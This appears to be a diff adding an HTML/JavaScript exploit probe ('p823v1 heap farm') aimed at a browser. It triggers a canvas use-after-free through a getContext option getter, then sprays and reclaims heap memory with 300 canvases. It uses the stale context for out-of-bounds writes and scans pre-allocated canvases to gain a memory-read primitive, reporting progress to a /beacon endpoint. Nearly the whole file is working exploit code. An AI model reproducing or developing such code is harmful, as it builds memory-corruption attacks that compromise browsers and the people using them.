@@ -1,0 +1,143 @@
+<!--
+  p823v1 — heap-farm: pre-allocate tall canvases BEFORE the far writes,
+  then scan each one for the far-write patterns.
+
+  p821b/p822 lesson: backings allocated AFTER the writes don't overlap.
+  The far-write plane of the stale ctx (48x1) reaches rows 1..65536+ —
+  if ANY pre-existing canvas's backing occupies that memory, its rows
+  will show our row-unique markers.
+
+  Design:
+    S1: pre-allocate a FARM of tall canvases at varied heights
+        (covers multiple size classes: 1K/4K/16K/64K rows)
+    S2: establish the UAF pair (stale/alias 48x1) via the standard
+        trigger + 300-spray + retag + identify
+    S3: far-write row-unique markers via stale at y=1000..65536
+    S4: scan every farm canvas's rows at the far-write offsets:
+        if any canvas shows a marker at its own row index that
+        corresponds to the stale's far row, we have read-side.
+    S5: negative control — the alias (48x1) rows near 0 still work.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p823v1 - heap farm far-read</title></head>
+<body><pre id="out">p823v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P823-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p823v1 start');
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function hexOf(id, n){
+  var s=''; var m=Math.min(n*4, id.data.length);
+  for (var j=0;j<m;j++) s += ('0'+id.data[j].toString(16)).slice(-2);
+  return s;
+}
+
+function main(){
+  /* S1: FARM pre-allocation — BEFORE the UAF pair */
+  var farm = [];
+  var heights = [1024, 4096, 16384, 65536];
+  for (var fi = 0; fi < heights.length; fi++){
+    try{
+      var fc = document.createElement('canvas');
+      fc.width = 48; fc.height = heights[fi];
+      var fx = fc.getContext('2d');
+      fx.fillStyle = '#000000'; fx.fillRect(0,0,48,heights[fi]);  // zero it
+      farm.push({h: heights[fi], ctx: fx, canvas: fc});
+      bk('FARM','alloc h='+heights[fi]+' ok');
+    }catch(e){ bk('FARM-ERR','h='+heights[fi]+': '+e.message); }
+  }
+
+  /* S2: UAF pair (standard) */
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  bk('S2-OK','aliasIdx='+aliasIdx);
+
+  /* S3: far-write unique markers via stale at 4 far rows */
+  var FAR  = [1000, 4096, 16384, 65536];
+  var EXP  = ['102040ff', '204080ff', '4080ffff', '80ff10ff'];
+  try{
+    var stamp=document.createElement('canvas'); stamp.width=4; stamp.height=1;
+    var sx=stamp.getContext('2d');
+    for (var fi=0; fi<FAR.length; fi++){
+      sx.fillStyle = ['rgb(16,32,64)','rgb(32,64,128)','rgb(64,128,255)','rgb(128,255,16)'][fi];
+      sx.fillRect(0,0,4,1);
+      var id = sx.getImageData(0,0,4,1);
+      try{ staleCtx.putImageData(id, 0, FAR[fi]); bk('W','y='+FAR[fi]+' ok'); }
+      catch(e){ bk('W-ERR','y='+FAR[fi]+': '+e.message); }
+    }
+  }catch(e){bk('W-ERR', e.message);}
+
+  /* S4: scan each farm canvas at the far-row offsets — if the stale's
+     far write landed in a farm canvas's declared row, that row shows
+     the marker. Note: farm canvas row N corresponds to stale far-row N
+     ONLY if the two backings overlap exactly (row-index == byte-offset
+     / pitch). We scan BOTH same-index and minus-1 (alignment probes). */
+  try{
+    for (var fi2=0; fi2<heights.length; fi2++){
+      var fh = heights[fi2];
+      if (fi2 >= farm.length) continue;
+      var fx = farm[fi2].ctx;
+      for (var fi3=0; fi3<FAR.length; fi3++){
+        var yFar = FAR[fi3];
+        if (yFar >= fh) continue;   // not declared in this farm canvas
+        var got = '';
+        try{
+          var idr = fx.getImageData(0, yFar, 1, 1);
+          got = hexOf(idr, 1);
+        }catch(e){ got='ERR'; }
+        if (got === EXP[fi3]){
+          bk('HIT','farm h='+fh+' row='+yFar+' MATCHES marker '+got);
+        } else {
+          bk('SCAN','farm h='+fh+' row='+yFar+' = '+got);
+        }
+      }
+    }
+  }catch(e){bk('S4-ERR', e.message);}
+
+  /* S5: control — alias row0 alive */
+  try{
+    var idn = alias.getImageData(0,0,1,1);
+    bk('S5','alias-row0='+hexOf(idn,1));
+  }catch(e){bk('S5-ERR', e.message);}
+
+  bk('DONE','p823 v1 complete');
+}
+setTimeout(main, 300);
+</script>
+</body>
+</html>
